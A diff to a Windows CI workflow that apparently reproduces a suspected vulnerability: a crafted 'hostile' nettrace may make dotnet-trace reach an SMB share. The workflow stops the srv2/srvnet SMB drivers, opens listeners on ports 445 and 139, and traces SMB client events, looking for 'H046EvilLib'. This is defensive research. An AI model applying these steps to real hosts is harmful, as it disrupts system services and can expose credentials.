@@ -78,7 +78,7 @@ jobs:
           Get-ChildItem C:\v4h046\trace-*.nettrace | Format-Table Name,Length
           Get-FileHash C:\v4h046\trace-local.nettrace,C:\v4h046\trace-unc.nettrace -Algorithm SHA256 | Format-Table Hash,Path
 
-      - name: Probe served symbolizer with loopback listeners on SMB ports
+      - name: Probe served symbolizer with loopback listeners and SMB client tracing
         shell: pwsh
         run: |
           $ErrorActionPreference = 'Continue'
@@ -89,9 +89,22 @@ jobs:
           Start-Sleep -Seconds 3
           $svc = Get-Service LanmanServer -ErrorAction SilentlyContinue
           Write-Host ("LANMANSERVER_AFTER status=" + $svc.Status)
+          Write-Host '=== 445 before driver stop ==='
           try { (Get-NetTCPConnection -LocalPort 445 -ErrorAction Stop | Format-Table LocalAddress,LocalPort,State,OwningProcess | Out-String) | Write-Host } catch { Write-Host ("GET_NETTCP_445_ERR " + $_.Exception.Message) }
           netsh interface ipv4 show excludedportrange protocol=tcp
-          Remove-Item C:\v4h046\listener-445.log,C:\v4h046\listener-139.log,C:\v4h046\l445.err,C:\v4h046\l445.out,C:\v4h046\l139.err,C:\v4h046\l139.out -ErrorAction SilentlyContinue
+          Write-Host '=== bindtest before driver stop ==='
+          python C:\v4h046\bindtest.py
+          Write-Host '=== srv2/srvnet query and stop attempts ==='
+          sc.exe query srv2 | Write-Host
+          sc.exe query srvnet | Write-Host
+          sc.exe stop srv2 | Write-Host
+          sc.exe stop srvnet | Write-Host
+          Start-Sleep -Seconds 3
+          Write-Host '=== 445 after driver stop ==='
+          try { (Get-NetTCPConnection -LocalPort 445 -ErrorAction Stop | Format-Table LocalAddress,LocalPort,State,OwningProcess | Out-String) | Write-Host } catch { Write-Host ("GET_NETTCP_445_ERR " + $_.Exception.Message) }
+          Write-Host '=== bindtest after driver stop ==='
+          python C:\v4h046\bindtest.py
+          Remove-Item C:\v4h046\listener-445.log,C:\v4h046\listener-139.log,C:\v4h046\l445.err,C:\v4h046\l445.out,C:\v4h046\l139.err,C:\v4h046\l139.out,C:\v4h046\smbclient.etl,C:\v4h046\smbclient.csv -ErrorAction SilentlyContinue
           $l445 = Start-Process -FilePath 'python' -ArgumentList @('C:\v4h046\listener.py','445','C:\v4h046\listener-445.log','420') -PassThru -WindowStyle Hidden -RedirectStandardOutput C:\v4h046\l445.out -RedirectStandardError C:\v4h046\l445.err
           $l139 = Start-Process -FilePath 'python' -ArgumentList @('C:\v4h046\listener.py','139','C:\v4h046\listener-139.log','420') -PassThru -WindowStyle Hidden -RedirectStandardOutput C:\v4h046\l139.out -RedirectStandardError C:\v4h046\l139.err
           Start-Sleep -Seconds 2
@@ -99,6 +112,9 @@ jobs:
           Write-Host ("L139_ALIVE=" + (-not $l139.HasExited))
           if (Test-Path C:\v4h046\l445.err) { Write-Host '--- l445.err ---'; Get-Content C:\v4h046\l445.err }
           if (Test-Path C:\v4h046\l139.err) { Write-Host '--- l139.err ---'; Get-Content C:\v4h046\l139.err }
+          Write-Host '=== SMBClient ETW start ==='
+          logman create trace v4h046smb -p Microsoft-Windows-SMBClient 0xffffffffffffffff 5 -o C:\v4h046\smbclient.etl -ets 2>&1 | Write-Host
+          Start-Sleep -Seconds 2
           Write-Host ("PHASE_HOSTILE_REPORT utc=" + (Get-Date).ToUniversalTime().ToString('o'))
           $rp = Start-Process -FilePath 'C:\v4h046\tools\dotnet-trace.exe' -ArgumentList @('report','C:\v4h046\trace-unc.nettrace','topN','-n','6') -PassThru -RedirectStandardOutput C:\v4h046\report-unc.txt -RedirectStandardError C:\v4h046\report-unc.err
           if (-not $rp.WaitForExit(180000)) { Write-Host 'REPORT_UNC_TIMEOUT_180S'; try { $rp.Kill() } catch {} }
@@ -114,15 +130,24 @@ jobs:
           & C:\v4h046\tools\dotnet-trace.exe report C:\v4h046\trace-local.nettrace topN -n 6 2>&1 | Tee-Object C:\v4h046\report-local.txt
           & C:\v4h046\tools\dotnet-trace.exe convert C:\v4h046\trace-local.nettrace --format Speedscope -o C:\v4h046\out-local.json 2>&1 | Tee-Object C:\v4h046\convert-local.txt
           Start-Sleep -Seconds 2
+          Write-Host '=== SMBClient ETW stop/format ==='
+          logman stop v4h046smb -ets 2>&1 | Write-Host
+          Start-Sleep -Seconds 2
+          if (Test-Path C:\v4h046\smbclient.etl) { tracerpt C:\v4h046\smbclient.etl -o C:\v4h046\smbclient.csv -of CSV -y 2>&1 | Write-Host }
+          if (Test-Path C:\v4h046\smbclient.csv) {
+            Write-Host '=== smbclient.csv matches for 127.0.0.1 / h046share / H046EvilLib ==='
+            Select-String -Path C:\v4h046\smbclient.csv -Pattern '127.0.0.1','h046share','H046EvilLib' | Select-Object -First 25 | ForEach-Object { $_.Line }
+          } else { Write-Host 'NO_SMBCLIENT_CSV' }
           Write-Host ("PHASE_LISTENER_LOGS utc=" + (Get-Date).ToUniversalTime().ToString('o'))
           Write-Host '=== listener-445.log ==='
           if (Test-Path C:\v4h046\listener-445.log) { Get-Content C:\v4h046\listener-445.log } else { Write-Host 'NO_445_LOG' }
           Write-Host '=== listener-139.log ==='
           if (Test-Path C:\v4h046\listener-139.log) { Get-Content C:\v4h046\listener-139.log } else { Write-Host 'NO_139_LOG' }
-          Write-Host '=== l445.err ==='
-          if (Test-Path C:\v4h046\l445.err) { Get-Content C:\v4h046\l445.err }
-          Write-Host '=== l139.err ==='
-          if (Test-Path C:\v4h046\l139.err) { Get-Content C:\v4h046\l139.err }
+          Write-Host '=== SMBClient event logs ==='
+          Get-WinEvent -ListLog *SMBClient* -ErrorAction SilentlyContinue | Format-Table LogName,RecordCount | Out-String | Write-Host
+          foreach ($ln in 'Microsoft-Windows-SmbClient/Connectivity','Microsoft-Windows-SmbClient/Security','Microsoft-Windows-SMBClient/Operational') {
+            try { (Get-WinEvent -LogName $ln -MaxEvents 15 -ErrorAction Stop | Select-Object TimeCreated,Id,LevelDisplayName,Message | Format-List | Out-String) | Write-Host } catch { Write-Host ("SMBLOG_ERR " + $ln + " " + $_.Exception.Message) }
+          }
           try { Stop-Process -Id $l445.Id -Force -ErrorAction SilentlyContinue } catch {}
           try { Stop-Process -Id $l139.Id -Force -ErrorAction SilentlyContinue } catch {}
 
